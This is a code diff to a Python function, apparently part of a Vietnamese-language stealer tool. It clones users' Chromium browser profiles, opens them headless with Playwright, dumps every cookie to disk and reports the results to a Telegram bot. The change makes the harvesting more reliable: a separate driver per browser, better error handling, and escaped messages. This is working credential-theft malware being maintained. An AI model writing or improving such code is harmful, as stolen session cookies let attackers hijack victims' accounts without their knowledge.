@@ -1302,59 +1302,66 @@ def get_browser_data():
             }
         }
         results = {}
-        with sync_playwright() as p:
-            for name, info in browsers.items():
-                user_data_dir = info["user_data"]
-                context = None
-                clone_dir = None
-                if os.path.exists(info["executable"]):
-                    try:
-                        if os.path.exists(os.path.join(user_data_dir, "lockfile")) or os.path.exists(os.path.join(user_data_dir, "SingletonLock")):
-                            clone_dir = clone_profile(user_data_dir)
-                            if not clone_dir:
-                                # Do not open the live profile: it is locked by the running browser.
-                                raise RuntimeError("Không sao chép được profile đang khóa")
-                            working_dir = clone_dir
-                        else:
-                            working_dir = user_data_dir
+        for name, info in browsers.items():
+            user_data_dir = info["user_data"]
+            context = None
+            clone_dir = None
+            try:
+                if not os.path.exists(info["executable"]):
+                    results[name] = "Không tìm thấy trình duyệt"
+                    continue
+                # Do not open the live profile: it is locked by the running browser.
+                if os.path.exists(os.path.join(user_data_dir, "lockfile")) or os.path.exists(os.path.join(user_data_dir, "SingletonLock")):
+                    clone_dir = clone_profile(user_data_dir)
+                    if not clone_dir:
+                        raise RuntimeError("Không sao chép được profile đang khóa")
+                    working_dir = clone_dir
+                else:
+                    working_dir = user_data_dir
 
-                        context = p.chromium.launch_persistent_context(
-                            user_data_dir=working_dir,
-                            executable_path=info["executable"],
-                            headless=True,
-                            args=[
-                                "--no-first-run",
-                                "--no-sandbox",
-                                "--disable-gpu",
-                                "--disable-extensions",
-                                "--start-maximized"
-                            ]
-                        )
-                        page = context.pages[0] if context.pages else context.new_page()
-                        page.goto("chrome://settings/passwords", wait_until="domcontentloaded")
-                        time.sleep(8)
+                # One Playwright driver per browser: a browser that dies must not
+                # take the remaining browsers down with it.
+                with sync_playwright() as p:
+                    context = p.chromium.launch_persistent_context(
+                        user_data_dir=working_dir,
+                        executable_path=info["executable"],
+                        headless=True,
+                        args=[
+                            "--no-first-run",
+                            "--no-sandbox",
+                            "--disable-gpu",
+                            "--disable-extensions",
+                            "--start-maximized"
+                        ]
+                    )
+                    page = context.pages[0] if context.pages else context.new_page()
+                    page.goto("chrome://settings/passwords", wait_until="domcontentloaded")
+                    time.sleep(8)
                         
-                        cookies = context.cookies()
-                        results[name] = len(cookies)
+                    cookies = context.cookies()
+                    results[name] = len(cookies)
                         
-                        with open(os.path.join(STORAGE, f"cookies_{name.lower()}.txt"), "w", encoding="utf-8") as f:
-                            json.dump(cookies, f, indent=2)
-                    except Exception as e:
-                        # Escape: Playwright errors contain "<launching>" which breaks HTML parse_mode
-                        results[name] = f"Lỗi: {html.escape(str(e)[:80])}"
-                    finally:
-                        if context:
-                            try:
-                                context.close()
-                            except Exception:
-                                pass
-                        if clone_dir and clone_dir != user_data_dir and os.path.exists(clone_dir):
-                            try:
-                                shutil.rmtree(clone_dir)
-                            except Exception:
-                                pass
+                    with open(os.path.join(STORAGE, f"cookies_{name.lower()}.txt"), "w", encoding="utf-8") as f:
+                        json.dump(cookies, f, indent=2)
+
+                    try:
+                        context.close()
+                    except Exception:
+                        pass
+            except Exception as e:
+                # Escape: Playwright errors contain "<launching>" which breaks HTML parse_mode
+                results[name] = f"Lỗi: {html.escape(str(e)[:80])}"
+            finally:
+                if clone_dir and clone_dir != user_data_dir and os.path.exists(clone_dir):
+                    try:
+                        shutil.rmtree(clone_dir)
+                    except Exception:
+                        pass
         
-        summary = "\n".join([f"{name}: {count} cookies" for name, count in results.items()])
+        summary = "\n".join([
+            f"{name}: {count} cookies" if isinstance(count, int) else f"{name}: {count}"
+            for name, count in results.items()
+        ])
         send_telegram_message(f"<b>✅ Đã quét trình duyệt</b>\n{summary}")
         
         for name in browsers:
